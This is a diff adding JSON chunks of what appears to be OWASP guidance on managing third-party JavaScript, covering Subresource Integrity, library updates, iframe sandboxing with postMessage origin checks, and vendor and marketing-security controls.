+      "chunkId": "third-party-js-015",
+      "text": "[Subresource Integrity](https://www.w3.org/TR/SRI/) will ensure that only the code that has been reviewed is executed. The developer generates integrity metadata for the vendor JavaScript, and adds it to the script element like this:\n\n```javascript\n<script src=\"https://analytics.vendor.com/v1.1/script.js\"\n   integrity=\"sha384-MBO5IDfYaE6c6Aao94oZrIOiC7CGiSNE64QUbHNPhzk8Xhm0djE6QqTpL0HzTUxk\"\n   crossorigin=\"anonymous\">\n</script>\n```\n\nIt is important to know that in order for SRI to work, the vendor host needs [CORS](https://www.w3.org/TR/cors/) enabled. Also it is good idea to monitor vendor JavaScript for changes in regular way. Because sometimes you can get **secure** but **not working** third-party code when the vendor decides to update it.",
+      "hash": "24c932e9f6a0084b59bf8709beb33fe54e184a7e2b3dd8903eb223178c21ddf1"
+    },
+    {
+      "sourceId": "third-party-js",
+      "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+      "section": "Keeping JavaScript libraries updated",
+      "chunkId": "third-party-js-016",
+      "text": "[OWASP Top 10:2025 A03 Software Supply Chain Failures](https://owasp.org/Top10/2025/A03_2025-Software_Supply_Chain_Failures/) describes the problem of using components with known vulnerabilities. This includes JavaScript libraries. JavaScript libraries must be kept up to date, as previous versions can have known vulnerabilities which can lead to the site typically being vulnerable to [Cross Site Scripting](https://owasp.org/www-community/attacks/xss/). There are several tools out there that can help identify such libraries. One such tool is the free open source tool [RetireJS](https://retirejs.github.io)",
+      "hash": "ff41d585e68094388d1526405e064516585bfa91d4f9efea382b2150af1913fa"
+    },
+    {
+      "sourceId": "third-party-js",
+      "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+      "section": "Sandboxing with iframe",
+      "chunkId": "third-party-js-017",
+      "text": "You can also put vendor JavaScript into an iframe from different domain (e.g. static data host). It will work as a \"jail\" and vendor JavaScript will not have direct access to the host page DOM and cookies.\n\nThe host main page and sandbox iframe can communicate between each other via the [postMessage mechanism](https://developer.mozilla.org/en-US/docs/Web/API/Window/postMessage).\n\nAlso, iframes can be secured with the iframe [sandbox attribute](https://web.dev/articles/sandboxed-iframes).\n\nFor high risk applications, consider the use of [Content Security Policy (CSP)](https://www.w3.org/TR/CSP2/) in addition to iframe sandboxing. CSP makes hardening against XSS even stronger.\n\n```html\n<!-- Some host, e.g. somehost.com, HTML code here -->\n <html>\n   <head></head>\n     <body>\n       ...\n       <!-- Include iframe with 3rd party vendor javascript -->\n       <iframe\n       src=\"https://somehost-static.net/analytics.html\"\n       sandbox=\"allow-same-origin allow-scripts\">\n       </iframe>\n   </body>\n </html>\n\n<!-- somehost-static.net/analytics.html -->\n <html>\n   <head></head>\n     <body>\n       ...\n       <script>\n       window.addEventListener(\"message\", receiveMessage, false);\n       function receiveMessage(event) {\n         if (event.origin !== \"https://somehost.com:443\") {\n           return;\n         } else {\n         // Make some DOM here and initialize other\n        //data required for 3rd party code\n         }\n       }\n       </script>\n       <!-- 3rd party vendor javascript -->\n       <script src=\"https://analytics.vendor.com/v1.1/script.js\"></script>\n       <!-- /3rd party vendor javascript -->\n   </body>\n </html>\n```",
+      "hash": "c78267e8420902faadb77518b1a837b171f788a0bdabf06457701e9a49e6181e"
+    },
+    {
+      "sourceId": "third-party-js",
+      "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+      "section": "Virtual iframe Containment",
+      "chunkId": "third-party-js-018",
+      "text": "This technique creates iFrames that run asynchronously in relation to the main page. It also provides its own containment JavaScript that automates the dynamic implementation of the protected iFrames based on the marketing tag requirements.",
+      "hash": "0a421b33a8156d9fa67eaf1ebfb430e62fd3e1777e19e7e90f7dd2f07bc6cc8e"
+    },
+    {
+      "sourceId": "third-party-js",
+      "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+      "section": "Vendor Agreements",
+      "chunkId": "third-party-js-019",
+      "text": "You can have the agreement or request for proposal with the 3rd parties require evidence that they have implemented secure coding and general corporate server access security. But in particular you need to determine the monitoring and control of their source code in order to prevent and detect malicious changes to that JavaScript.",
+      "hash": "326ba52f4c6cd5eaea64c147789e5cfd659762d968a7282e5d2854ee2a89dd65"
+    },
+    {
+      "sourceId": "third-party-js",
+      "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+      "section": "MarTechSec",
+      "chunkId": "third-party-js-020",
+      "text": "Marketing Technology Security\n\nThis refers to all aspects of reducing the risk from marketing JavaScript. Controls include\n\n1. Contractual controls for risk reduction; the contracts with any MarTech company should include a requirement to show evidence of code security and code integrity monitoring.\n2. Contractual controls for risk transference: the contracts with any MarTech company could include a penalty for serving malicious JavaScript\n3. Technical controls for malicious JavaScript execution prevention; Virtual Iframes,\n4. Technical controls for malicious JavaScript identification; [Subresource Integrity](https://developer.mozilla.org/en-US/docs/Web/Security/Subresource_Integrity).\n5. Technical controls including client side JavaScript malicious behavior in penetration testing requirements.",
+      "hash": "9777dc2a932ec7adc4fe7c4bf6c9b4d7ace6569b7d557416b060f2febf6a9e15"
+    },
+    {
+      "sourceId": "third-party-js",
+      "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+      "section": "MarSecOps",
+      "chunkId": "third-party-js-021",
+      "text": "Marketing Security Operations\n\nThis refers to the operational requirements to maintain some of the technical controls. This involves possible cooperation and information exchange between the marketing team, the martech provider and the run or operations team to update the information in the page controls (SRI hash change, changes in pages with SRI), the policies in the Virtual iFrames, tag manager configuration, data layer changes etc.\n\nThe most complete and preventive controls for any site containing non-trivial marketing tags are -\n\n1. A controlled collector and server-side vendor integrations to reduce third-party browser code; a data layer alone does not enforce code isolation.\n\n2. [Subresource Integrity](https://developer.mozilla.org/en-US/docs/Web/Security/Subresource_Integrity).\n\n3. Virtual frame Containment.\n\nThe MarSecOps requirements to implement technical controls at the speed of change that marketing wants or without a significant number of dedicated resources, can make data layer and Subresource Integrity controls impractical.",
+      "hash": "70e5372ce2d00e794396691894f19e6083d528b6215eb49498a0db4541cfbd0f"
+    },
+    {
+      "sourceId": "third-party-js",
+      "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+      "section": "References",
+      "chunkId": "third-party-js-022",
+      "text": "- [W3C: Subresource Integrity](https://www.w3.org/TR/sri/)\n- [W3C: Content Security Policy Level 3](https://www.w3.org/TR/CSP3/)\n- [MDN: Window.postMessage()](https://developer.mozilla.org/en-US/docs/Web/API/Window/postMessage)",
+      "hash": "f447446c9593519bc187202a9aea7a10fa54c357811d670625ff75f0a5f25233"
+    }
+  ]
+}
